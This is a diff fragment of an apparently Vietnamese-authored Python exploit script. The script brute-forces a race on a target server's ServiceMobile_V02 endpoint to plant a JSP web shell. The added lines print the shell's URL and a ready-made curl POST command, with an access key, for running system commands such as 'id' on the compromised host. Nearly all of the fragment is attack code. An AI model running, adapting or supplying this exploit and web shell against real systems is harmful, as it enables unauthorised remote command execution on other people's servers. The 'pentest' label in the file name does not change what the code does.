@@ -36,9 +36,6 @@ Content-Type: application/json
 
 
 
-
-
-
 # Author: kh4nhlb
 
 import socket, threading, re, time, struct
@@ -215,9 +212,9 @@ for bt in brute_threads:
 print(f"\n{'='*50}")
 if "HIT" in results:
     t_val, status, resp = results["HIT"]
+    shell_url = f"http://{TARGET_HOST}:{TARGET_PORT}/ServiceMobile_V02/{t_val}vcspentest.jsp"
     print(f"[*] THANH CONG!")
-    print(f"[*] URL: http://{TARGET_HOST}:{TARGET_PORT}/ServiceMobile_V02/{t_val}vcspentest.jsp?cmd=id")
-    print(f"\n{resp}")
+    print(f"[*] Shell URL: {shell_url}")
+    print(f"[*] Dung: curl -X POST '{shell_url}' -d 'k=d434edb4b643fc69&c=id'")
 else:
     print("[!] Khong hit. Chay lai vai lan.")
-
